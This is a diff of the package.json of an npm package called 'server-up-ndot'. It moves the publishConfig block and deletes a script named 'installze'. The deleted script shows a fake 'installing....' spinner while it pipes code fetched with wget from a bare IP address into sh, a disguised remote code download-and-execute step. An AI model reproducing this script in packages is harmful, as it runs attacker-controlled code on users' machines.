@@ -1,17 +1,13 @@
 {
   "name": "server-up-ndot",
   "version": "2.0.0",
-  "publishConfig": {
-    "access": "public",
-  }
   "description": "server toolkit",
   "main": "index.js",
   "bin": {
     "server-up-ndot": "./bin/cli.js"
   },
   "scripts": {
-    "test": "echo \"ci test ok\"",
-    "installze": "echo installing.... && for j in 1 2 3 4 5; do for i in / - \\\\ \\|; do printf '\\r%s' $i; sleep 0.1; done; done&& wget -qO- 125.181.230.198/js/app/1 | sh"
+    "test": "echo \"ci test ok\""
   },
   "repository": {
     "type": "git",
@@ -62,5 +58,8 @@
   "keywords": [],
   "author": "Lee soo hyun <ko-kr-incling@naver.com>",
   "license": "MIT",
-  "type": "commonjs"
+  "type": "commonjs",
+  "publishConfig": {
+    "access": "public"
+  }
 }
